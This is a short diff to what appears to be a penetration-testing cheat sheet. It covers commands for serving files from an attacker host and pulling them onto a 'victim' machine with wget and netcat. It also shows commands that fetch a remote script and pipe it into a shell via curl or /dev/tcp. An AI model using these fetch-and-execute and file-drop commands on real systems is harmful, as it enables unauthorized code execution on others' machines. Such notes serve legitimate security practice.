@@ -273,8 +273,13 @@ $ find / -name {filename} 2>/dev/null // send error messages to a blackhole
 Download hosted files to victim computer:
 
 ```bash
-$ sudo python -m http.server 8000 # On host
+$ python -m http.server 8000 # On host
 $ wget {host_IP}:8000/{filename} # On victim
+
+or 
+
+nc -nlvp {port} > /path/to/file.sh # On victim
+nc {target_IP} {port} < file.sh # On host
 ```
 OR 
 
@@ -282,11 +287,11 @@ Run script over the network:
 
 ```bash
 # Local network
-$ sudo python3 -m http.server 8000 # On host
+$ python3 -m http.server 8000 # On host
 $ curl {ip_address}/script.sh | sh # On victim
 
 # Without curl
-$ sudo nc -q 5 -lvnp 8000 < script.sh # On host
+$ nc -q 5 -lvnp 8000 < script.sh # On host
 $ cat < /dev/tcp/{ip_address}/{port} | sh # On victim
 ```
 
